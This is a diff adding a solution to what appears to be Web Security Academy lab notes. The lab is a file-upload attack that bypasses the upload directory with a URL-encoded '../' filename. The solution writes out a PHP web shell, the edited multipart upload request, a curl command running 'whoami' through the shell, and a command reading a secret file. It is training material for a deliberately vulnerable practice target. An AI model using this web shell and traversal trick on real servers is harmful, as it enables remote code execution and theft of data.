@@ -69,5 +69,33 @@
 - Solution
 
     1. Log in as `wiener:peter`.
+    2. Upload an sample image.
+    3. Right click to the uploaded image to find out where it was uploaded `/files/avatars/image.png`.
+    4. **D**uplicate the POST request to upload a webshell `<?php system($_GET['cmd']); ?>`.
+    5. **ea** to open and edit the request-body.
+        ```diff
+          -----------------------------33535606952856614791034043163
+       - Content-Disposition: form-data; name="avatar"; filename="image.php"
+       + Content-Disposition: form-data; name="avatar"; filename="../image.php"
+          Content-Type: image/png
+
+          <?php system($_GET['cmd']); ?>
+          -----------------------------33535606952856614791034043163
+          Content-Disposition: form-data; name="user"
+
+          wiener
+          -----------------------------33535606952856614791034043163
+          Content-Disposition: form-data; name="csrf"
+
+          k6OY4oqfcG4TmjX5toKp6DmEgUiW8cBi
+          -----------------------------33535606952856614791034043163--
+        ```
+    6. Notice the GET request of the uploaded image endpoint does not reflect a change
+    7. Trying stuff is encouraged. `..%2Fimage.php` works!
+    8. Verify we have a shell upload with
+        ```sh
+        curl "https://uuid.web-security-academy.net/files/avatars/../image.php?cmd=whoami"
+        ```
+    9. Exfiltrate flag with `cmd=cat%20/home/carlos/secret`.
 
 </details>
